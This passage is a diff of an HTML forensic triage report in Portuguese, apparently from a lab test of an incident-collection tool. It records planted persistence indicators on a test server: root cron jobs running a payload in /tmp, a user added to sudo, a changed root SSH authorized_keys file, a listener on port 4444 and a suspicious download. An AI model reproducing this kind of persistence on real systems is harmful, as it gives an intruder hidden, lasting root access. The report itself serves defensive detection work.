/usr/local/bin/pentefino-lab-atualiza.sh &gt;/dev/null 2&gt;&amp;1</td><td>arquivos/etc/cron.d/pentefino-lab-script</td></tr><tr><td><span class="sev alta">alta</span></td><td>Entradas de cron</td><td>novo</td><td class="d">/etc/cron.d/pentefino-lab-script: 0 0 30 2 * root sh /tmp/.pentefino-lab/payload.sh</td><td>arquivos/etc/cron.d/pentefino-lab-script</td></tr><tr><td><span class="sev alta">alta</span></td><td>Entradas de cron</td><td>novo</td><td class="d">/etc/cron.d/pentefino-lab: */30 * * * * root /bin/true pentefino-lab-cron</td><td>arquivos/etc/cron.d/pentefino-lab</td></tr><tr><td><span class="sev alta">alta</span></td><td>Grupos privilegiados</td><td>novo</td><td class="d">sudo: labpentefino</td><td>arquivos/etc/group</td></tr><tr><td><span class="sev media">média</span></td><td>Contas com shell</td><td>novo</td><td class="d">labpentefino (uid 1001, /bin/bash)</td><td>arquivos/etc/passwd</td></tr><tr><td><span class="sev media">média</span></td><td>Executáveis em pastas temporárias</td><td>novo</td><td class="d">/tmp/.pentefino-lab/payload.sh | 2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69</td><td>arquivos/temporarios.csv</td></tr><tr><td><span class="sev media">média</span></td><td>Portas em escuta</td><td>novo</td><td class="d">tcp 127.0.0.1:4444 | /usr/bin/python3.12</td><td>rede/conexoes_proc.csv</td></tr><tr><td><span class="sev baixa">baixa</span></td><td>Executáveis de processos</td><td>novo</td><td class="d">/usr/bin/python3.12</td><td>processos/processos_proc.csv</td></tr>
 </tbody></table></div></section>
 
 
@@ -369,7 +369,7 @@ Firefox de labtriagem | https://triagem-lab.example.com/ferramenta-lab.exe -&gt;
 <p class="ajuda">Lido do histórico de 1 perfil(is) de navegador (Chrome, Edge e derivados do Chromium; Firefox). O hash SHA-256 só existe nos navegadores baseados no Chromium. As visitas estão em navegacao.csv e, as mais recentes, na linha do tempo.</p>
 <input type="search" data-alvo="tdown" placeholder="Filtrar downloads (ex.: .exe, nome do site, usuário)…">
 <div class="tabela"><table id="tdown"><thead><tr><th style="width:150px">Início (UTC)</th><th>Navegador</th><th>Usuário</th><th>URL</th><th>Arquivo gravado</th><th>Tamanho</th><th>Estado</th></tr></thead><tbody>
-<tr><td>2026-12-11 18:50:01</td><td>Firefox</td><td>labtriagem</td><td class="d">https://triagem-lab.example.com/ferramenta-lab.exe</td><td class="d">/home/labtriagem/Downloads/ferramenta-lab.sh</td><td>4096</td><td>concluído</td></tr>
+<tr><td>2026-12-14 14:14:13</td><td>Firefox</td><td>labpentefino</td><td class="d">https://pentefino-lab.example.com/ferramenta-lab.exe</td><td class="d">/home/labpentefino/Downloads/ferramenta-lab.sh</td><td>4096</td><td>concluído</td></tr>
 </tbody></table></div></section>
 
 <section class="card longa" id="linha"><h2>Linha do tempo (<span id="lt-total">44</span> eventos)</h2>
@@ -381,22 +381,22 @@ Firefox de labtriagem | https://triagem-lab.example.com/ferramenta-lab.exe -&gt;
 <div class="tabela"><table id="tlinha"><thead><tr><th style="width:12px"></th><th style="width:150px">Horário (UTC)</th><th>Fonte</th><th>Tipo</th><th>Descrição</th></tr></thead><tbody></tbody></table></div>
 <button id="lt-mais" style="display:none;margin-top:8px">mostrar mais</button>
 <noscript><p>Ative o JavaScript para navegar pela linha do tempo, ou abra linha_do_tempo.csv.</p></noscript>
-<script type="application/json" id="lt-dados">[{"t":"2022-08-02 15:34:43","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/nsswitch.conf","a":"arquivos/etc/nsswitch.conf"},{"t":"2024-02-05 02:31:16","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.daily/dpkg","a":"arquivos/etc/cron.daily/dpkg"},{"t":"2024-03-22 10:11:44","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.daily/apt-compat","a":"arquivos/etc/cron.daily/apt-compat"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/crontab","a":"arquivos/etc/crontab"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.d/.placeholder","a":"arquivos/etc/cron.d/.placeholder"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.hourly/.placeholder","a":"arquivos/etc/cron.hourly/.placeholder"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.daily/.placeholder","a":"arquivos/etc/cron.daily/.placeholder"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.weekly/.placeholder","a":"arquivos/etc/cron.weekly/.placeholder"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.monthly/.placeholder","a":"arquivos/etc/cron.monthly/.placeholder"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/bash.bashrc","a":"arquivos/etc/bash.bashrc"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/labtriagem/.bashrc","a":"arquivos/home/labtriagem/.bashrc"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/ubuntu/.bashrc","a":"arquivos/home/ubuntu/.bashrc"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/labtriagem/.profile","a":"arquivos/home/labtriagem/.profile"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/ubuntu/.profile","a":"arquivos/home/ubuntu/.profile"},{"t":"2024-04-08 14:38:40","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.d/e2scrub_all","a":"arquivos/etc/cron.d/e2scrub_all"},{"t":"2024-04-22 13:04:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/profile","a":"arquivos/etc/profile"},{"t":"2024-04-22 13:04:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/profile.d/01-locale-fix.sh","a":"arquivos/etc/profile.d/01-locale-fix.sh"},{"t":"2024-04-22 13:04:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/root/.bashrc","a":"arquivos/root/.bashrc"},{"t":"2024-04-22 13:04:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/root/.profile","a":"arquivos/root/.profile"},{"t":"2026-09-06 14:29:43","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/os-release","a":"arquivos/etc/os-release"},{"t":"2026-10-15 15:58:12","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/systemd/system/dbus-org.freedesktop.resolve1.service","a":"arquivos/etc/systemd/system/dbus-org.freedesktop.resolve1.service"},{"t":"2026-10-15 15:58:12","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/systemd/system/dbus-org.freedesktop.timesync1.service","a":"arquivos/etc/systemd/system/dbus-org.freedesktop.timesync1.service"},{"t":"2026-11-20 14:03:06","f":"arquivos","ti":"arquivo coletado modificado","d":"/var/log/wtmp","a":"arquivos/var/log/wtmp"},{"t":"2026-11-20 14:03:06","f":"arquivos","ti":"arquivo coletado modificado","d":"/var/log/btmp","a":"arquivos/var/log/btmp"},{"t":"2026-12-11 18:40:01","f":"navegador","ti":"página visitada","d":"https://www.example.org/ Exemplo (Firefox de labtriagem)","a":"arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"},{"t":"2026-12-11 18:49:27","f":"processos","ti":"início de processo","d":"bash (PID 1) bash /src/rodar.sh","a":"processos/processos_proc.csv"},{"t":"2026-12-11 18:49:28","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/hosts","a":"arquivos/etc/hosts"},{"t":"2026-12-11 18:49:28","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/resolv.conf","a":"arquivos/etc/resolv.conf"},{"t":"2026-12-11 18:49:31","f":"navegador","ti":"página visitada","d":"https://triagem-lab.example.com/baixar TRIAGEM-LAB baixar ferramenta (Firefox de labtriagem)","a":"arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"},{"t":"2026-12-11 18:49:58","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.d/triagem-lab","a":"arquivos/etc/cron.d/triagem-lab"},{"t":"2026-12-11 18:49:58","f":"arquivos","ti":"arquivo coletado modificado","d":"/root/.ssh/authorized_keys","a":"arquivos/root/.ssh/authorized_keys"},{"t":"2026-12-11 18:49:59","f":"processos","ti":"início de processo","d":"python3 (PID 2631) python3 -m http.server 4444 --bind 127.0.0.1","a":"processos/processos_proc.csv"},{"t":"2026-12-11 18:50:00","f":"processos","ti":"início de processo","d":"triagem (PID 2713) triagem coletar -caso INC-2027-001 -responsavel Ana Souza -obs Alerta do monitoramento: conexao de saida suspeita -perfil completo -saida coletas -base coletas/srv-web01_BASE-2027_20261211T184958Z.zip -chave chaves/assinatura/triagem_chave_privada.pem -regras repo/docs/exemplos/regras -amostras chaves/cifragem/triagem_cifra_chave_publica.txt","a":"processos/processos_proc.csv"},{"t":"2026-12-11 18:50:00","f":"pastas temporárias","ti":"arquivo modificado","d":"/tmp/.triagem-lab/payload.sh","a":"arquivos/temporarios.csv"},{"t":"2026-12-11 18:50:00","f":"pastas temporárias","ti":"arquivo modificado","d":"/var/tmp/triagem-lab-suid","a":"arquivos/temporarios.csv"},{"t":"2026-12-11 18:50:00","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/passwd","a":"arquivos/etc/passwd"},{"t":"2026-12-11 18:50:00","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/group","a":"arquivos/etc/group"},{"t":"2026-12-11 18:50:01","f":"achado","ti":"achado crítica","d":"Script chamado pelo cron contém comando suspeito: /usr/local/bin/triagem-lab-atualiza.sh","a":"persistencia/cron_alvos.jsonl","n":"crítica","x":true},{"t":"2026-12-11 18:50:01","f":"navegador","ti":"página visitada","d":"https://triagem-lab.example.com/ferramenta-lab.exe ferramenta-lab.exe (Firefox de labtriagem)","a":"arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"},{"t":"2026-12-11 18:50:01","f":"navegador","ti":"download","d":"https://triagem-lab.example.com/ferramenta-lab.exe -\u003e /home/labtriagem/Downloads/ferramenta-lab.sh (Firefox de labtriagem, concluído)","a":"arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"},{"t":"2026-12-11 18:50:01","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite","a":"arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"},{"t":"2026-12-11 18:50:01","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite-wal","a":"arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite-wal"},{"t":"2026-12-11 18:50:01","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.d/triagem-lab-script","a":"arquivos/etc/cron.d/triagem-lab-script"},{"t":"2026-12-11 18:50:01","f":"triagem-forense","ti":"início da coleta","d":"caso INC-2027-001 por Ana Souza","a":"manifesto.json"}]</script>
+<script type="application/json" id="lt-dados">[{"t":"2022-08-02 15:34:43","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/nsswitch.conf","a":"arquivos/etc/nsswitch.conf"},{"t":"2024-02-05 02:31:16","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.daily/dpkg","a":"arquivos/etc/cron.daily/dpkg"},{"t":"2024-03-22 10:11:44","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.daily/apt-compat","a":"arquivos/etc/cron.daily/apt-compat"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/crontab","a":"arquivos/etc/crontab"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.d/.placeholder","a":"arquivos/etc/cron.d/.placeholder"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.hourly/.placeholder","a":"arquivos/etc/cron.hourly/.placeholder"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.daily/.placeholder","a":"arquivos/etc/cron.daily/.placeholder"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.weekly/.placeholder","a":"arquivos/etc/cron.weekly/.placeholder"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.monthly/.placeholder","a":"arquivos/etc/cron.monthly/.placeholder"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/bash.bashrc","a":"arquivos/etc/bash.bashrc"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/labpentefino/.bashrc","a":"arquivos/home/labpentefino/.bashrc"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/ubuntu/.bashrc","a":"arquivos/home/ubuntu/.bashrc"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/labpentefino/.profile","a":"arquivos/home/labpentefino/.profile"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/ubuntu/.profile","a":"arquivos/home/ubuntu/.profile"},{"t":"2024-04-08 14:38:40","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.d/e2scrub_all","a":"arquivos/etc/cron.d/e2scrub_all"},{"t":"2024-04-22 13:04:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/profile","a":"arquivos/etc/profile"},{"t":"2024-04-22 13:04:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/profile.d/01-locale-fix.sh","a":"arquivos/etc/profile.d/01-locale-fix.sh"},{"t":"2024-04-22 13:04:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/root/.bashrc","a":"arquivos/root/.bashrc"},{"t":"2024-04-22 13:04:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/root/.profile","a":"arquivos/root/.profile"},{"t":"2026-09-06 14:29:43","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/os-release","a":"arquivos/etc/os-release"},{"t":"2026-10-15 15:58:12","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/systemd/system/dbus-org.freedesktop.resolve1.service","a":"arquivos/etc/systemd/system/dbus-org.freedesktop.resolve1.service"},{"t":"2026-10-15 15:58:12","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/systemd/system/dbus-org.freedesktop.timesync1.service","a":"arquivos/etc/systemd/system/dbus-org.freedesktop.timesync1.service"},{"t":"2026-11-20 14:03:06","f":"arquivos","ti":"arquivo coletado modificado","d":"/var/log/wtmp","a":"arquivos/var/log/wtmp"},{"t":"2026-11-20 14:03:06","f":"arquivos","ti":"arquivo coletado modificado","d":"/var/log/btmp","a":"arquivos/var/log/btmp"},{"t":"2026-12-14 14:04:13","f":"navegador","ti":"página visitada","d":"https://www.example.org/ Exemplo (Firefox de labpentefino)","a":"arquivos/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite"},{"t":"2026-12-14 14:13:34","f":"processos","ti":"início de processo","d":"bash (PID 1) bash /src/rodar.sh","a":"processos/processos_proc.csv"},{"t":"2026-12-14 14:13:34","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/hosts","a":"arquivos/etc/hosts"},{"t":"2026-12-14 14:13:34","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/resolv.conf","a":"arquivos/etc/resolv.conf"},{"t":"2026-12-14 14:13:43","f":"navegador","ti":"página visitada","d":"https://pentefino-lab.example.com/baixar PENTEFINO-LAB baixar ferramenta (Firefox de labpentefino)","a":"arquivos/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite"},{"t":"2026-12-14 14:14:11","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.d/pentefino-lab","a":"arquivos/etc/cron.d/pentefino-lab"},{"t":"2026-12-14 14:14:11","f":"arquivos","ti":"arquivo coletado modificado","d":"/root/.ssh/authorized_keys","a":"arquivos/root/.ssh/authorized_keys"},{"t":"2026-12-14 14:14:12","f":"processos","ti":"início de processo","d":"python3 (PID 2635) python3 -m http.server 4444 --bind 127.0.0.1","a":"processos/processos_proc.csv"},{"t":"2026-12-14 14:14:12","f":"processos","ti":"início de processo","d":"pentefino (PID 2721) pentefino coletar -caso INC-2027-001 -responsavel Ana Souza -obs Alerta do monitoramento: conexao de saida suspeita -perfil completo -saida coletas -base coletas/srv-web01_BASE-2027_20261214T141410Z.zip -chave chaves/assinatura/pentefino_chave_privada.pem -regras repo/docs/exemplos/regras -amostras chaves/cifragem/pentefino_cifra_chave_publica.txt","a":"processos/processos_proc.csv"},{"t":"2026-12-14 14:14:13","f":"pastas temporárias","ti":"arquivo modificado","d":"/tmp/.pentefino-lab/payload.sh","a":"arquivos/temporarios.csv"},{"t":"2026-12-14 14:14:13","f":"pastas temporárias","ti":"arquivo modificado","d":"/var/tmp/pentefino-lab-suid","a":"arquivos/temporarios.csv"},{"t":"2026-12-14 14:14:13","f":"achado","ti":"achado crítica","d":"Script chamado pelo cron contém comando suspeito: /usr/local/bin/pentefino-lab-atualiza.sh","a":"persistencia/cron_alvos.jsonl","n":"crítica","x":true},{"t":"2026-12-14 14:14:13","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/passwd","a":"arquivos/etc/passwd"},{"t":"2026-12-14 14:14:13","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/group","a":"arquivos/etc/group"},{"t":"2026-12-14 14:14:13","f":"navegador","ti":"página visitada","d":"https://pentefino-lab.example.com/ferramenta-lab.exe ferramenta-lab.exe (Firefox de labpentefino)","a":"arquivos/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite"},{"t":"2026-12-14 14:14:13","f":"navegador","ti":"download","d":"https://pentefino-lab.example.com/ferramenta-lab.exe -\u003e /home/labpentefino/Downloads/ferramenta-lab.sh (Firefox de labpentefino, concluído)","a":"arquivos/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite"},{"t":"2026-12-14 14:14:13","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite","a":"arquivos/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite"},{"t":"2026-12-14 14:14:13","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite-wal","a":"arquivos/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite-wal"},{"t":"2026-12-14 14:14:13","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.d/pentefino-lab-script","a":"arquivos/etc/cron.d/pentefino-lab-script"},{"t":"2026-12-14 14:14:13","f":"pentefino-forense","ti":"início da coleta","d":"caso INC-2027-001 por Ana Souza","a":"manifesto.json"}]</script>
 </section>
 
 <section class="card" id="coleta"><h2>Dados da coleta</h2><div class="grid">
 <div><span>Caso</span>INC-2027-001</div><div><span>Responsável</span>Ana Souza</div>
 <div><span>Equipamento</span>srv-web01 (linux/amd64)</div><div><span>Executado como</span>root (administrador)</div>
 <div><span>Perfil</span>completo</div><div><span>Duração</span>0s</div>
-<div><span>Ferramenta da coleta</span>triagem-forense v1.0.0-dev</div><div><span>Pacote analisado</span>srv-web01_INC-2027-001_20261211T185001Z.zip</div>
-<div style="grid-column:1/-1"><span>SHA-256 da ferramenta</span><code>0b01fe92a15207211d80556f200f718bedb36a22bb3113ed62af528d88b70498</code></div>
+<div><span>Ferramenta da coleta</span>pentefino-forense v1.0.0-dev</div><div><span>Pacote analisado</span>srv-web01_INC-2027-001_20261214T141413Z.zip</div>
+<div style="grid-column:1/-1"><span>SHA-256 da ferramenta</span><code>fbd45c9401220b0499b4d660d415604c23782840d9ebc19ae04d2b0f198d7fe8</code></div>
 </div>
 
 
 </section>
 </main>
 <div class="escala"></div>
-<footer>Gerado por triagem-forense v1.0.0-dev em 2026-12-11 18:50:01 UTC · Análise automática para triagem; confirme os achados antes de tomar decisões definitivas.</footer>
+<footer>Gerado por pentefino-forense v1.0.0-dev em 2026-12-14 14:14:13 UTC · Análise automática para triagem; confirme os achados antes de tomar decisões definitivas.</footer>
 <script>
 (function(){
   var ativos={};
